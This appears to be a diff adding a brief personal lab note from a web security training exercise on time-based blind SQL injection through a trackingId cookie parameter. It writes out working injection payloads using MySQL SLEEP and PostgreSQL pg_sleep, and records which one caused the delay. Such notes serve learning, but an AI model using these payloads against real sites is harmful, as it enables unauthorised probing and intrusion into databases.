@@ -1,0 +1,14 @@
+Lab: Blind SQL injection with time delays
+
+vulnerable parameter = trackingId
+
+Goal :
+- to prove that the field is vulnerable to blind SQLi (time based)
+
+Analysis : 
+
+select tracking-id from tracking-id table whefre trackingID= '6MfTMDBD1uEcljFe' || (SELECT pg_sleep(10))--';
+
+' || (SELECT SLEEP(10))-- -> it is not MySQL database
+
+' || (SELECT pg_sleep(10))-- -> it is vulnerable PostgreSQL database 
